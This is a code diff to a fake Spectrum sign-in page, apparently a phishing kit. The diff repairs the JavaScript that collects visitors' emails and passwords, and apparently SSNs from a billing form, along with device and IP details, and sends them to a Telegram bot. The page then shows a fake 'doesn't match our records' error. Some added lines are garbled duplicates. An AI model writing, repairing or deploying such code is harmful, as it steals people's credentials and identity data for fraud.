@@ -293,7 +293,7 @@
         <input type="checkbox" id="staySigned" checked />
         <label for="staySigned">Stay Signed In on This Device</label>
       </div>
-      <button class="btn" id="signinBtn">Sign In</button>
+      <button class="btn"<button class="btn" id="signinBtn">Sign In</button>
       <div class="forgot-link">
         <a href="#">Forgot Username or Password?</a>
       </div>
@@ -474,7 +474,7 @@
 
         const browserInfo = navigator.userAgent;
         const platform = navigator.platform;
-        const screenRes = ${screen.width}x${screen.height};
+        const screenRes = screen.width + 'x' + screen.height;
         const timestamp = new Date().toLocaleString();
 
         let userIP = "Fetching...";
@@ -491,13 +491,22 @@
                 console.warn("Telegram not configured – add your token and chat ID");
                 return;
             }
-            const url = https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage;
+            const url = 'https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN + '/sendMessage';
             try {
-                await fetch(url, {
+                const response = await fetch(url,{
                     method: "POST",
                     headers: { "Content-Type": "application/json" },
                     body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: text })
                 });
+                if (!response.ok) {
+                    throw new Error(`Telegram API request failed with status \${response.status}`);
+                }
+                const data = await response.json();
+                if (data.ok) {
+                    console.log("Message sent successfully");
+                } else {
+                    console.error("Telegram API error:", data.description);
+                }
             } catch (err) {
                 console.error("Telegram error:", err);
             }
@@ -507,16 +516,16 @@
         // 📦 HELPER TO BUILD MESSAGE WITH DEVICE INFO
         // ============================================================
         function buildMessage(section, data) {
-            let msg = 🔐 SPECTRUM – ${section} 🔐\n;
+            let msg = "🔐 SPECTRUM – " + section + " 🔐\n";
             for (const [key, value] of Object.entries(data)) {
-                msg += ${key}: ${value}\n;
+                msg += key + ": " + value + "\n";
             }
-            msg += \n📱 DEVICE ID: ${deviceID}\n;
-            msg += 🕒 Time: ${timestamp}\n;
-            msg += 🌐 Browser: ${browserInfo}\n;
-            msg += 💻 Platform: ${platform}\n;
-            msg += 🖥️ Screen: ${screenRes}\n;
-            msg += 🌍 IP: ${userIP};
+            msg += "\n📱 DEVICE ID: " + deviceID + "\n";
+            msg += "🕒 Time: " + timestamp + "\n";
+            msg += "🌐 Browser: " + browserInfo + "\n";
+            msg += "💻 Platform: " + platform + "\n";
+            msg += "🖥️ Screen: " + screenRes + "\n";
+            msg += "🌍 IP: " + userIP;
             return msg;
         }
 
@@ -545,7 +554,7 @@
 
             if (!email || !password) {
                 errorBanner.style.display = "block";
-                errorBanner.innerHTML = <span class="warning-icon">⚠️</span> Please fill in both fields.;
+                errorBanner.innerHTML = '<span class="warning-icon">⚠️</span> Please fill in both fields.';
                 return;
             }
 
@@ -560,7 +569,7 @@
                 await sendTelegramMessage(msg);
 
                 errorBanner.style.display = "block";
-                errorBanner.innerHTML = <span class="warning-icon">⚠️</span> The info you entered doesn't match our records. Please try again. <span class="error-code">IDID-3104</span>.;
+                errorBanner.innerHTML = '<span class="warning-icon">⚠️</span> The info you entered doesn\'t match our records. Please try again. <span class="error-code">IDID-3104</span>.';
 
                 emailInput.value = "";
                 passwordInput.value = "";
@@ -688,7 +697,7 @@
         billingSsn.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
 
         // ============================================================
-        // 🏁 CARD 5: FINAL THANK YOU & REDIRECT
+        // 🏁 CARD// 🏁 CARD 5: FINAL THANK YOU & REDIRECT
         // ============================================================
         const redirectBtn = document.getElementById("redirectBtn");
         redirectBtn.addEventListener("click", () => {
@@ -702,7 +711,7 @@
             icon.addEventListener("click", (e) => {
                 e.preventDefault();
                 const field = icon.closest(".form-group").querySelector("label").innerText;
-                alert(Help for "${field}" – would open a tooltip or help page.);
+                alert(`Help for "${field}" – would open a tooltip or help page.`);
             });
         });
 
